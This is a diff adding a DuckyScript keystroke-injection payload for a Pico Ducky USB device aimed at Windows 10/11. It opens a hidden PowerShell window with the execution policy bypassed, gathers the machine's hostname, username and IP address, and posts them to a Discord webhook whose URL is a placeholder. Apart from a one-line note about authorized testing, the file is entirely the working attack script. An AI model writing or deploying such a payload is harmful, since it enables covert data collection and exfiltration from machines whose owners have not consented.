@@ -1,0 +1,28 @@
+REM Discord Webhook Message Sender
+REM Sends system info to Discord webhook
+REM Target: Windows 10/11
+REM NOTE: For authorized security testing only
+REM REPLACE THE WEBHOOK URL WITH YOUR OWN!
+
+DELAY 2000
+GUI r
+DELAY 500
+STRING powershell -WindowStyle Hidden -ExecutionPolicy Bypass
+ENTER
+DELAY 1000
+STRING $webhook = "YOUR_DISCORD_WEBHOOK_URL_HERE";
+ENTER
+STRING $hostname = $env:COMPUTERNAME;
+ENTER
+STRING $username = $env:USERNAME;
+ENTER
+STRING $ip = (Get-NetIPAddress -AddressFamily IPv4 | Where-Object {$_.InterfaceAlias -notlike "*Loopback*"} | Select-Object -First 1).IPAddress;
+ENTER
+STRING $message = "**Pico Ducky Executed!**`n``````Hostname: $hostname`nUsername: $username`nIP: $ip`n``````";
+ENTER
+STRING $body = @{content=$message} | ConvertTo-Json;
+ENTER
+STRING Invoke-RestMethod -Uri $webhook -Method Post -Body $body -ContentType 'application/json';
+ENTER
+STRING exit
+ENTER
